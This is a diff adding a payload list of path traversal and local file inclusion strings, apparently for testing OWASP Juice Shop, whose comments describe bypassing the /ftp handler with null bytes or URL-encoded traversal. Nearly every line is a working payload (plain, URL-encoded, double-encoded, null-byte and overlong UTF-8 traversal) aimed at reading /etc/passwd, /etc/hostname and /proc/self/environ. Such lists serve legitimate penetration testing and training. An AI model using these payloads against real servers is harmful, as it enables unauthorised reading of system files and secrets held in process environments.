@@ -1,0 +1,22 @@
+# Path traversal / LFI payloads — read server-side files via a file/URL parameter.
+# Juice Shop: the /ftp static handler rejects path escapes but is bypassed with a null
+# byte or URL-encoded traversal (e.g. /ftp/acquisitions.md%2500.md).
+
+../../../../etc/passwd
+../../../../../../etc/passwd
+..%2f..%2f..%2f..%2fetc%2fpasswd
+..%2f..%2f..%2fetc%2fpasswd
+%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+....//....//....//etc/passwd
+/etc/passwd
+/etc/hostname
+/proc/self/environ
+
+# --- null-byte variants (legacy runtimes that truncate at NUL) ---
+../../../../etc/passwd%00
+../../../../etc/passwd%00.html
+%2e%2e%2f%2e%2e%2fetc%2fpasswd%00
+..%252f..%252f..%252fetc%252fpasswd
+..%252f..%252f..%252fetc%252fpasswd%2500
+..%c0%af..%c0%af..%c0%afetc%c0%afpasswd
